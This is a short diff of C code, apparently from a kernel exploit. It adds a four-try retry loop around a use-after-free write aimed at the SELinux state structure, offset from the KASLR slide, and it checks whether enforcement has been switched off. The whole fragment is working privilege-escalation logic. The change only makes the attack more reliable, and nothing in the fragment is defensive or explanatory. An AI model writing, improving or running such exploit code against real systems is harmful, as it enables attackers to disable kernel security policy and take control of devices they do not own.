@@ -1026,11 +1026,13 @@ int main(int argc, char **argv) {
     int avc_ok = 0;
     int caps_ok = 0;
     if (prep == 0 && !g_avc_only) {
-        uint32_t enf = 0xffffffffu;
-        (void)direct_uaf_write(slide + SELINUX_LINK - 7, 1);
-        if (write(go, "R", 1) == 1 && read_full(st, &enf, sizeof(enf)) == 0) {
-            P("[*] selinux_state-7 enforce=%u\n", enf);
-            if (enf == 0) avc_ok = 1;
+        for (int t = 0; t < 4 && !avc_ok; t++) {
+            uint32_t enf = 0xffffffffu;
+            (void)direct_uaf_write(slide + SELINUX_LINK - 7, 1);
+            if (write(go, "R", 1) == 1 && read_full(st, &enf, sizeof(enf)) == 0) {
+                P("[*] selinux_state-7 enforce=%u (try %d/4)\n", enf, t + 1);
+                if (enf == 0) avc_ok = 1;
+            }
         }
     }
 
